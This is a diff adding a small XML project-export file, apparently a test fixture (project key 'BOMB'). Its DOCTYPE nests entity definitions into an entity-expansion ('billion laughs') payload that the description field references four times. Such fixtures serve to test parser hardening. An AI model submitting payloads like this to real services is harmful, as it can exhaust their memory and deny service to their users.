@@ -1,0 +1,10 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE export [
+  <!ENTITY a "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa">
+  <!ENTITY b "&a;&a;&a;&a;&a;&a;&a;&a;&a;&a;&a;&a;&a;&a;&a;&a;&a;&a;&a;&a;">
+  <!ENTITY c "&b;&b;&b;&b;&b;&b;&b;&b;&b;&b;&b;&b;&b;&b;&b;&b;&b;&b;&b;&b;">
+  <!ENTITY d "&c;&c;&c;&c;&c;&c;&c;&c;&c;&c;&c;&c;&c;&c;&c;&c;&c;&c;&c;&c;">
+]>
+<export version="7.55">
+  <project id="1"><pkey>BOMB</pkey><name><![CDATA[&d;]]></name><description>&d;&d;&d;&d;</description></project>
+</export>
